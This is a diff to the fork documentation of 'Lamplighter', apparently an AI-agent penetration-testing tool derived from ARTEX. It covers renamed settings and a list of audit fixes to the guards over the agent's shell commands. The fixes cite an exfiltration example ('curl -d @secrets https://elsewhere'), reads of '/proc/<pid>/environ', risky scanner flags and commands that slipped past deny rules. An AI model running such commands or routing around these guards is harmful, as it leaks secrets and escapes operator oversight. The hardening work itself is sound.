@@ -8,11 +8,23 @@ behind these changes is [LAMPLIGHTER-PLAN.md](LAMPLIGHTER-PLAN.md).
 
 ## Names
 
-What a person reads says Lamplighter. These internal names stay ARTEX's, because nobody sees them
+What a person reads or sets says Lamplighter (2026-11-25, owner's decision):
+
+- settings are `LAMPLIGHTER_*`. `config.ApplyLamplighterEnv`, first thing in `main`, copies each
+  one to its `ARTEX_*` name when that is not set, so ARTEX's code reads it unchanged and an
+  `ARTEX_*` name still works;
+- the program is `lamplighter` (`/app/lamplighter` in the image, `./lamplighter` from a local
+  build; `/app/artex` stays as a link), the Docker service and container are `lamplighter`, and
+  the database and its user are `lamplighter`. `scripts/lamplighter-rename.sh` moves an install
+  made with the ARTEX names.
+
+Expect a conflict wherever an upstream merge touches the renamed lines of the README and docs:
+reword ARTEX's new text the same way. These internal names stay ARTEX's, because nobody sets them
 and renaming them would conflict on every merge:
 
-- the Go module path `github.com/Autumn-27/artex` and the `cmd/artex` binary;
-- `ARTEX_*` settings, the `artex` container and image, the `artex` database and user;
+- the Go module path `github.com/Autumn-27/artex` and the `cmd/artex` source directory;
+- ARTEX's own build variables (`ARTEX_IMAGE`, `ARTEX_VERSION`, `ARTEX_OUTPUT`) and the `artex:local`
+  base image, and ARTEX's `docker-compose.yml`, which Lamplighter no longer uses;
 - the account's login subject `ARTEX` (`server/auth.go` signs tokens with it and refuses any
   other username at sign-in);
 - HTTP headers (`X-ARTEX-HAR-*`, `X-Artex-Hook`) and the `X-Keenable-Title: ARTEX` header sent to
@@ -33,17 +45,21 @@ and renaming them would conflict on every merge:
 | 3 | `web/src/lib/auth.ts` | `getCurrentUser()` shows the subject `ARTEX` as `Lamplighter` | Account name in the sidebar |
 | 3 | `web/src/hooks/use-current-user.ts` | `FALLBACK.name` is `Lamplighter` | Account name before the token is read |
 | 4 | `web/src/app/(auth)/login/page.tsx` | Terms title, version line, preamble, Article 1 and Article 4 | Lamplighter's terms, crediting ARTEX and its authors |
-| 5 | `README.md` | A Lamplighter block above ARTEX's text | Credit and modification date (AGPL-3.0 section 5(a)) |
+| 5 | `README.md` | A Lamplighter block at the top, and ARTEX's text below it reworded: the program is called Lamplighter, clone and `cd` commands name `AES256Afro/Lamplighter`, the shields.io badges are gone, the prebuilt image, release archives, attestations and update check are named as ARTEX's, and "About this fork" names both changelogs | Credit and modification date (AGPL-3.0 section 5(a)); the README is what a person reads first. `ARTEX_*` settings and the `artex` binary, container, image and database are unchanged. Expect conflicts here on every upstream merge: take ARTEX's new text and reword it the same way |
 | 6 | `web/src/app/(main)/system/notify/page.tsx` | Imports `@/lamplighter/notify-kinds`; the channel-type picker lists `shownNotifyKinds(meta.kinds)`; a new channel starts as the first shown kind, else `webhook` | Hides DingTalk, Feishu and WeCom. `_components/channel-fields.ts` and the server's registry are left alone: 12 Go test files use those kinds (the plan said four; counted again 2026-11-22), and an existing channel of a hidden kind keeps its label |
 | 6 | `web/src/app/(main)/system/notify/page.tsx` | The page's description names webhook, Telegram and email instead of DingTalk, Feishu and WeCom | It described the hidden channels |
 | 7 | `web/src/i18n/index.ts` | `LOCALES` lists English only; the Turkish and Chinese entries are commented out | English only. `detectLocale()` is unchanged: with only English listed it always returns `"en"`. `locales/tr.json` and `locales/zh-CN.json` stay |
 | 7 | `web/scripts/i18n.test.mjs` | Three tests of Turkish and Chinese selection skip with a reason; one test appended: every saved preference and browser language gives English | Keeps `npm run test:i18n`, which CI runs, passing |
 | 8 | `web/src/app/(main)/system/llm/page.tsx` | The create form starts as `openai`: the `format` state's initial value and the reset when the sheet opens; the format comment says so | Local servers (LM Studio, Ollama, vLLM) speak the OpenAI format. A stored profile with no format still opens as Anthropic |
-| 9 | `web/src/app/(main)/_components/main-content.tsx` | The update banner reads "Upstream ARTEX {version} is available." | The check (opt-in, `ARTEX_UPDATE_CHECK`) still reads BaaRai/ARTEX's releases; the banner says whose release it is |
+| 9 | `web/src/app/(main)/_components/main-content.tsx` | The update banner reads "Upstream ARTEX {version} is available." | The check (opt-in, `LAMPLIGHTER_UPDATE_CHECK`) still reads BaaRai/ARTEX's releases; the banner says whose release it is |
 | 10 | `extension/manifest.json`, `extension/popup.html`, `extension/background.js` | Name, title, description, popup heading, field labels, help text and the missing-settings error say Lamplighter | Browser extension's visible text. The `artex_token` storage key it names is unchanged |
 | — | `web/src/app/(main)/system/settings/noise-profile-card.tsx` | The card's description says Lamplighter where it named the program | Visible text not in the plan's table |
+| — | `docs/*.md` except Lamplighter's own (`LAMPLIGHTER*.md`, `HANDOFF-WINDOWS.md`), and `boxpilot/lamplighter.yaml` comments | "ARTEX" as the program's name in prose says Lamplighter. Internal names, code values (the HAR creator `ARTEX`), `ARTEX_*` settings and links to BaaRai/ARTEX are unchanged; `docs/ARCHITECTURE.md` links to `../README.md#architecture` instead of ARTEX's README | Visible text. On an upstream merge, reword a conflicting line the same way |
 | — | `server/notify_api.go` | The channel test message says "a Lamplighter notification channel" | A person reads it on the receiving device |
 | — | `cmd/artex/main.go` | Startup line "Lamplighter (ARTEX {version}) backend listening on …" | Shown in the container log and System → Logs; the version is ARTEX's build version |
+| — | `screenshots/*.png` | Retaken from the console's demo mode (`NEXT_PUBLIC_MOCK=1`, 1600×1000, light theme, Next's dev badge removed) | The README's screenshots showed ARTEX's name and logo. To retake them, run the demo, open each page and capture at that size |
+| — | `web/src/lib/mock/data.ts`, `web/src/lib/api.ts` (`mockReport`), `web/src/app/(main)/system/logs/page.tsx` (`MOCK_LOGS`) | The demo's sample report title, worker User-Agent, agent prompts and startup log line say Lamplighter | Visible in the demo and the screenshots |
+| — | `web/media/dashboard.png` | Deleted | An unreferenced banner of the admin template the console was built from ("Studio Admin") |
 | P1 | `server/server.go` | `Handler()` calls `s.registerLamplighterRoutes(mux)` after `registerSideRoutes` | Lamplighter's API routes, behind the same `requireAuth` |
 | P1 | `server/task_llm.go` | `currentFor` asks `r.lamplighterOverride(ctx, sel)` before the agent binding | An escalated worker run resolves to the frontier profile although the worker is bound to a local one |
 | P1 | `server/engine.go` | `runIntent` calls `e.lamplighterEscalate(...)` after the model_error reruns, before `stopHeartbeat()` | Escalation: reruns an empty local-tier step once on the frontier profile |
@@ -57,21 +73,21 @@ and renaming them would conflict on every merge:
 | M1 | `server/server.go` | The console route calls `lamplighterConsoleHeaders(w.Header())` after `consoleHeaders` | A second Content-Security-Policy on console documents (audit B-5, in part): `img-src 'self' data: blob:; object-src 'none'; base-uri 'self'`. No `script-src` yet: the exported pages' inline scripts need build-time hashes |
 | M1 | `web/src/components/markdown.tsx` | An `img` entry in `components` renders a link, `[image: alt]`, instead of an `<img>` | Markdown images (audit E-11): reports and transcripts carry text shaped by the target and the model, and an image URL is fetched when the page opens, with no click |
 | M1 | `scripts/backup.sh` | `umask 077` after `set -euo pipefail`, with a comment | Backups (audit D-4): the dump and the data archive, which holds the capture CA key and the traffic index, were written 0644 |
-| M2 | `update.sh` | `update_docker` sources `scripts/lamplighter-compose.sh` after the `.env` check | The Docker update (audit F-8) ran `docker compose build artex` and `up -d artex` with ARTEX's compose file alone, which put plain ARTEX in place of `lamplighter:local`. The sourced file sets `COMPOSE_FILE` to both compose files unless one is already set, in the environment or in `.env` |
+| M2 | `update.sh` | `update_docker` sources `scripts/lamplighter-compose.sh` after the `.env` check | The Docker update (audit F-8) ran `docker compose build lamplighter` and `up -d artex` with ARTEX's compose file alone, which put plain ARTEX in place of `lamplighter:local`. The sourced file sets `COMPOSE_FILE` to both compose files unless one is already set, in the environment or in `.env` |
 | M2 | `db/secrets.go` | `InitSecrets` calls `lamplighterRekey(ctx, conn, box)` before the key check | Key rotation (audit D-11): a stored secret that did not open under `secret.key` stopped startup, and ARTEX knows one key. With `LAMPLIGHTER_SECRET_KEY_PREVIOUS` set, such values are opened under that key and sealed again under the current one |
 | M2 | `README.md`, `docs/OPS.md` | Backups: Lamplighter's backup and restore scripts in place of the `gunzip … \| psql` restore; OPS.md section 4 describes `LAMPLIGHTER_SECRET_KEY_PREVIOUS` | The documented restore (audit D-2, F-19) loaded a dump into a database startup had already filled: every table with rows was skipped and `psql` reported success. In OPS.md the command also read `$POSTGRES_USER` from the host shell, where it is not set |
 | M3 | `intercept/argv_compound.go` | `argvCompoundMatches` reads the command through `lamplighterShellCommand(toolName, input)` instead of requiring `Bash`; the unused `encoding/json` import is gone | Argv deny and ask rules (audit C-1) read `shell_open`, `shell_send` and `Monitor`, which run shell text too |
 | M3 | `intercept/intercept.go` | `Match` keeps `unchecked := lamplighterUncheckedDecision(r, …)` for the first deny or ask argv rule that cannot check the command, returns it after the loop, and returns it instead of a later allow. In `ruleMatches`, an argv allow also needs `!lamplighterAllowRefused(toolName, input)` | Fail closed (audit C-1): a command that does not parse, whose program is only known at run time, or that nests more shells than the walker follows went through every argv rule. Now it waits for the operator (timeout: deny). Allow rules (audit C-2): "always allow nmap" no longer covers `--script`, `-sC` or a run-time argument; the same for the risky flags of tcpdump, wget, curl, msfconsole, nuclei, aria2c and sqlmap |
 | M3 | `intercept/closed_judge.go` | A ninth question, `QExfiltration`, at the end of `closedQuestions`; `decideClosed` calls `lamplighterExfiltrationDecision(by)` before the unknown and read-only steps, and its last line asks (`no_pentest_signal`) instead of allowing; `closedReviewVersion` is 6 | Judge (audit C-5): it had no question for sending data out, so `curl -d @secrets https://elsewhere` could pass as read-only; and a write the model did not call a pentest technique was allowed |
 | M3 | `guard/guard.go` | The target-only branch calls `g.lamplighterTargetOnly(ctx, ev, cmd)` after `MatchBuiltin`; `persist` also covers `intercept.IsLamplighterApprovalTool`; persistence calls go through `LamplighterMatchPersistence` | Planner and main agent (audit C-3): the operator's deny rules now reach them (ask rules still do not, so the planner is never left waiting on an approval). `delete_assets_by_host` (audit C-6) needs an approval: it deletes from the asset library every task shares and no rule or judge saw it |
-| M3 | `agent/toolrag.go` | `save_task_credential` and `list_task_credentials` in `toolRAGCore` | With `ARTEX_TOOL_RAG` on, the tools the overview tells the worker to use could be filtered out (audit C-15) |
+| M3 | `agent/toolrag.go` | `save_task_credential` and `list_task_credentials` in `toolRAGCore` | With `LAMPLIGHTER_TOOL_RAG` on, the tools the overview tells the worker to use could be filtered out (audit C-15) |
 | M3 | `hardening/intercept-rules.sql`, `hardening/README.md` | The git rule takes `-C <dir>` and `-c <name=value>` before `clone`; the keys rule matches any `/proc/<x>/environ`; the README says the deny rules now reach the planner and the main agent | Audit F-14: `git -C /tmp clone` and `/proc/$$/environ` did not match |
 | M3 | `intercept/argv_compound_test.go`, `intercept/closed_judge_test.go`, `guard/guard_test.go`, `server/target_gate_scope_test.go` | Expectations changed where ARTEX tested the old behaviour: an unchecked command may ask, `shell_open` meets argv rules, a clean non-pentest write asks, the prompt digest, and the target-only guard applies a user deny rule (one gate check fewer) | Each changed line carries a `Lamplighter:` comment |
 | M4 | `server/auth.go` | `sessionOK` refuses `s.lamplighterSessionRevoked(token)`; `requireAuth` answers 415 when `!lamplighterAuthBodyOK(r)` on the exempt routes and 403 when `!s.lamplighterScopeAllows(tok, r)`; the login and change-password limiters key on `lamplighterLimitKey(clientIP(…))` | Sessions (audit B-4, E-12, B-3, B-6): sign-out now ends the token on the server; the extension's token can only send traffic; a foreign page cannot send a text/plain sign-in; an IPv6 host gets one limiter bucket per /64 |
 | M4 | `server/server.go` | `cors` sets its headers only when `lamplighterCORSOrigin(r)` returns an origin | ARTEX sent `Access-Control-Allow-Origin: *` on every API response (audit B-3). The console is same-origin; only `next dev` needs CORS, and `dev.sh` sets `LAMPLIGHTER_CORS_ORIGINS` |
 | M4 | `server/csrf_test.go` | `TestCookieCSRFThroughRealMux` sends its setup and sign-in bodies as `application/json` (`jsonBody`) | The sign-in routes refuse other content types now |
 | M4 | `server/lamplighter_tiers.go` | `registerLamplighterRoutes` calls `s.registerLamplighterSessionRoutes(mux)` | The routes below |
-| M4 | `traffic/socks5.go` | The method negotiation hands a client that is not on loopback to `lamplighterSOCKS5Remote(conn, hasUserPass)` | Audit D-12: any username and password were accepted from any address, so a non-loopback `ARTEX_SOCKS5_ADDR` made an open proxy. Remote clients now need `LAMPLIGHTER_SOCKS5_PASSWORD` |
+| M4 | `traffic/socks5.go` | The method negotiation hands a client that is not on loopback to `lamplighterSOCKS5Remote(conn, hasUserPass)` | Audit D-12: any username and password were accepted from any address, so a non-loopback `LAMPLIGHTER_SOCKS5_ADDR` made an open proxy. Remote clients now need `LAMPLIGHTER_SOCKS5_PASSWORD` |
 | M4 | `notify/email.go` | Without STARTTLS on offer, `lamplighterPlaintextAllowed(cfg, host)` decides | Audit D-23: the message went out unencrypted when no account was set. Now it needs the channel's Allow unencrypted switch, or a relay on this machine |
 | M4 | `install.sh`, `dev.sh` | The local PostgreSQL container publishes `127.0.0.1:5432`; `dev.sh` runs the backend on `127.0.0.1:8787` with `LAMPLIGHTER_CORS_ORIGINS` defaulting to `*` | Audit B-7, B-8: both listened on every interface |
 | M4 | `web/src/lib/auth.ts` | The token cookie is `Secure` when the console is served over https | Audit E-13 |
@@ -101,6 +117,12 @@ and renaming them would conflict on every merge:
 | M8 | `server/server_mgmt.go` | The multipart exemption from the body cap needs `lamplighterUploadRoute(r)`; a skill zip entry over the cap is refused; skill overwrite goes through `lamplighterSwapSkill`; skill delete removes the files before the rows | Audit B-17, B-19 |
 | M8 | `config/config.go` | `buildDSN` joins host and port with `net.JoinHostPort` | Audit B-18: an IPv6 host made an invalid URL |
 | M8 | `server/decode_limit_test.go` | `TestMultipartBodyIsNotGivenTheJSONCap` posts to `/api/workspace/upload` | Only the upload routes are exempt now |
+| Rename | `cmd/artex/main.go`, `cmd/artex-archive-check/main.go` | `main` starts with `config.ApplyLamplighterEnv()` | `LAMPLIGHTER_*` settings |
+| Rename | `server/env_scrub.go` | `LAMPLIGHTER_SECRET_KEY_PREVIOUS` joins the scrubbed names | It is read at startup and is a secret |
+| Rename | `start.sh`, `start.bat` | Run `./lamplighter` (`lamplighter.exe`), falling back to `./artex`; the log prefix is `[lamplighter]` | The program's name |
+| Rename | `Dockerfile.lamplighter` | `/app/artex` becomes `/app/lamplighter`, with `/app/artex` a link to it | The program's name in the image |
+| Rename | `install.sh`, `update.sh`, `reset-password.sh`, `scripts/backup.sh` | Local builds write `./lamplighter`; the Docker steps name the `lamplighter` service; database defaults are `lamplighter` | The service and database names |
+| Rename | `README.md`, `CONTRIBUTING.md`, `SECURITY.md`, `docs/*.md`, `hardening/README.md`, `boxpilot/lamplighter.yaml`, `.env.example` | Settings named `LAMPLIGHTER_*`; commands name the `lamplighter` service and program | Expect conflicts on these lines at upstream merges |
 
 Strings Lamplighter changes are plain text, not `t()` calls. The page is English only (patch 7), and
 `npm run test:i18n` requires every `t()` key to exist in `tr.json` and `zh-CN.json`, which stay as
@@ -128,7 +150,9 @@ Upstream never edits these, so they never conflict.
 | `docs/LAMPLIGHTER-PLAN.md` | The fork plan, approved 2026-11-22 |
 | `web/src/lamplighter/notify-kinds.ts` | The notifier kinds the page hides (patch 6) |
 | `Dockerfile.lamplighter` | Patch 11: ARTEX's image plus naabu 2.7.0, tlsx 1.4.0, gau 2.2.4, Opengrep 1.33.1, testssl.sh 3.2.5, Impacket 0.13.1 and NetExec 1.5.1. The downloaded tools are pinned by SHA-256 and NetExec by commit; Impacket and NetExec's Python dependencies are pinned by version only, without hashes (audit A-16). Base images are pinned by digest (M6). A HEALTHCHECK on `GET /api/ready`, which BoxPilot waits for (Big Box, below) |
-| `docker-compose.lamplighter.yml` | Patch 11: builds ARTEX's image (service `artex-image`, scale 0) and runs `lamplighter:local` as the `artex` service |
+| `docker-compose.lamplighter.yml` | Patch 11, standalone since the rename: PostgreSQL (database and user `lamplighter`), ARTEX's image built by `artex-image` (scale 0), and `lamplighter:local` run as the `lamplighter` service with `LAMPLIGHTER_*` settings |
+| `config/lamplighter_env.go`, `config/lamplighter_env_test.go` | The rename: `ApplyLamplighterEnv` copies `LAMPLIGHTER_*` settings to the `ARTEX_*` names the code reads, and drops the `LAMPLIGHTER_` copy of a secret |
+| `scripts/lamplighter-rename.sh` | The rename: moves an install made with the ARTEX names (backup, database and user renamed in place, `.env` settings renamed, `lamplighter` service started) |
 | `scripts/lamplighter-hooks.sh` | Checks every hook in the table above by a marker string, that each logo and icon file is still the lantern (git blob hash) and that no new logo-like file or `alt="ARTEX"` has appeared. Run it after every upstream merge; update it with the table |
 | `.github/workflows/lamplighter-upstream.yml` | Weekly (Mondays 06:17 UTC, or by hand): merges `upstream/main` into `lamplighter/upstream-<date>`, runs the hook check and `scripts/verify.sh` with PostgreSQL, then opens a pull request (with the `LAMPLIGHTER_UPSTREAM_TOKEN` secret) or an issue. Three jobs (M6, audit A-15): `merge` hands the merge on as a git bundle, `verify` runs upstream's code with no secret, and `publish` pushes the bundle's branch with the token and runs nothing from the repository |
 | `.github/workflows/lamplighter-ci.yml` | M6: on every pull request and push to `main`, the hook check and `scripts/test-lamplighter-compose.sh`, shellcheck on every tracked `*.sh`, the web `test:tamper-hooks` suite, Biome's errors in the files a pull request changes (not on upstream-merge branches), and Docker's build checks on both Dockerfiles |
@@ -147,7 +171,7 @@ Upstream never edits these, so they never conflict.
 | `agent/lamplighter_redact.go`, `agent/lamplighter_redact_test.go` | M1: blanks task passwords and bbot API keys in what the activity log keeps |
 | `scripts/lamplighter-backup.sh` | M2: one backup of the database (through `scripts/backup.sh`), `data/` and `keys/`. The traffic index goes in as a snapshot made with SQLite's backup call inside the `artex` container (audit A-8, D-6) |
 | `scripts/lamplighter-restore.sh` | M2: restores such a backup into an empty database, after dumping the current one and moving `data/` and `keys/` aside (audit D-2) |
-| `scripts/lamplighter-compose.sh` | M2: sourced by the two scripts above and by `update.sh`. `ll_env` reads one value from `.env` without sourcing the file; `COMPOSE_FILE` defaults to ARTEX's compose file plus Lamplighter's overlay |
+| `scripts/lamplighter-compose.sh` | M2: sourced by the two scripts above and by `update.sh`. `ll_env` reads one value from `.env` without sourcing the file; `COMPOSE_FILE` defaults to `docker-compose.lamplighter.yml` |
 | `scripts/test-lamplighter-compose.sh` | M2: tests of `ll_env` and the `COMPOSE_FILE` default |
 | `db/lamplighter_rekey.go`, `db/lamplighter_rekey_test.go` | M2: re-seals stored secrets from the previous key at startup; the test needs PostgreSQL |
 | `intercept/lamplighter_gates.go`, `intercept/lamplighter_gates_test.go` | M3: the shell text of each shell tool, the unchecked-command approval, the risky flags of allow rules, the approval for `delete_assets_by_host`, the operator's deny rules for the target-only guard and the exfiltration question. The test file holds the obfuscation corpus every deny or ask rule must stop or send to the operator |
@@ -198,8 +222,11 @@ Upstream never edits these, so they never conflict.
 ## Running it
 
 ```
-docker compose -f docker-compose.yml -f docker-compose.lamplighter.yml up -d --build
+docker compose up -d --build
 ```
+
+`.env` (from `.env.example`) sets `COMPOSE_FILE=docker-compose.lamplighter.yml`, which runs on its own;
+without it, `docker compose` would start ARTEX's `docker-compose.yml` instead.
 
 `lamplighter:local` is 8.97 GB on this computer (arm64), against 7.98 GB for ARTEX's image,
 measured 2026-11-22. NetExec is built in its own stage with a Rust toolchain, because
@@ -328,12 +355,12 @@ limit moves no binding.
   (`127.0.0.1` and `host.docker.internal`, ports 1234 and 11434) and at addresses the owner adds
   (at most 32). The fixed ones are dialled as code-owned exact `host:port`, as ARTEX does for its
   default Ollama address; added ones pass ARTEX's model URL guard, so a private one must also be in
-  `ARTEX_LLM_PRIVATE_ENDPOINTS`. Profiles it creates use the keyless `ollama` format and, for LM
+  `LAMPLIGHTER_LLM_PRIVATE_ENDPOINTS`. Profiles it creates use the keyless `ollama` format and, for LM
   Studio, the context the model is loaded with.
 
 Cost notes, measured 2026-11-22 with the planner on Claude Sonnet 5.5 and workers on Qwen 3.5 9B:
 
-- ARTEX's run budget (`ARTEX_TASK_BUDGET_TOKENS`) is global and counts every token in a task,
+- ARTEX's run budget (`LAMPLIGHTER_TASK_BUDGET_TOKENS`) is global and counts every token in a task,
   local ones too. One Qwen worker step on Juice Shop used 46 calls and 1,314,427 input tokens,
   so a 1,000,000 cap stopped that task (task 5) before its planner's next round. A cap meant for
   hosted spend only works when the workers are not local. The hosted-token cap (next section)
@@ -391,7 +418,7 @@ that used any, and reaching the cap sends a message to every enabled notificatio
   retester conversations, the intercept judge. A side question about a task records the task's id,
   so its hosted tokens count toward that task. An environment-only configuration (no profile) is
   neither counted nor refused.
-- ARTEX's `ARTEX_TASK_BUDGET_TOKENS` is separate and still counts every token, local ones too.
+- ARTEX's `LAMPLIGHTER_TASK_BUDGET_TOKENS` is separate and still counts every token, local ones too.
   Leave it unset to cap only hosted spend.
 
 Measured 2026-11-22 with the cap's own query on this Mac's database: task 5 used 123,527 hosted
@@ -425,7 +452,7 @@ BoxPilot's catalog at v1.254.0, as host or container ports. The plan's list (sec
 8790 (BaselineWatch), 8795 (OpenPlaud), 8796 (Plaud2Claude), 8797 and 8798 (TheySpy) are taken
 now. The check reads the catalog again on every run.
 
-`ARTEX_SECRET_KEY` is not set. ARTEX accepts it only as 32 bytes in standard base64 or hex
+`LAMPLIGHTER_SECRET_KEY` is not set. ARTEX accepts it only as 32 bytes in standard base64 or hex
 (`db/secrets.go`, `parseSecretKey`), and a secret BoxPilot generates is 24 bytes in base64url,
 which ARTEX would refuse at start. Unset, ARTEX writes `keys/secret.key` on first start, and
 BoxPilot backs it up with the database it unlocks. Restore them together.
@@ -451,7 +478,7 @@ needs an arm64 build, which it does not have yet.
   catalog, and renders its compose file for both reaches.
 - Each of these was made to fail on purpose on 2026-11-23 and was reported: the proxy left on
   Tailscale Serve, the proxy on the home network, port 8790 (BaselineWatch's), port 8787, a
-  generated `ARTEX_SECRET_KEY`, a folder over `/app/skills`, an id without `private-`, a
+  generated `LAMPLIGHTER_SECRET_KEY`, a folder over `/app/skills`, an id without `private-`, a
   misspelled setting, a 20-second stop grace, a field BoxPilot does not know, and a database user
   that differs from Lamplighter's.
 - Run on this Mac on 2026-11-23: an arm64 image built from this tree, started from the compose file
